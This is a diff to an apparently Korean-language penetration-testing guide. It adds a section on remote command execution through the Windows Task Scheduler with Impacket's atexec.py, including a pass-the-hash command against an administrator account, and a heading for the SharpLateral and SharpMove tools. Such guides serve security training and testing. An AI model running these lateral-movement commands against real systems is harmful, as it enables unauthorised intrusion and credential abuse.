@@ -46,6 +46,18 @@ Impacket의 `atexec.py`는 작업 스케줄러 서비스를 통해 원격 명령
 atexec.py 'DOMAIN'/'USER':'PASSWORD'@'target_ip' whoami
 ```
 
+### <span class="translation-source-anchor" id="impacket-atexec-via-smb"></span>SMB를 통한 Impacket `atexec`
+
+작업 스케줄러를 통해 명령을 실행합니다(SMB를 통해 _\pipe\atsvc_ 사용).\
+**kali**에서는 /usr/share/doc/python3-impacket/examples/에 있습니다.
+
+```bash
+./atexec.py [[domain/]username[:password]@]<targetName or address> "command"
+./atexec.py -hashes <LM:NT> administrator@10.10.10.175 "whoami"
+```
+
+### <span class="translation-source-anchor" id="sharplateral-and-sharpmove"></span>SharpLateral 및 SharpMove
+
 SharpLateral은 예약된 작업을 통한 실행 방식을 제공합니다:<sup>[[3]](#references)</sup>
 
 ```bash
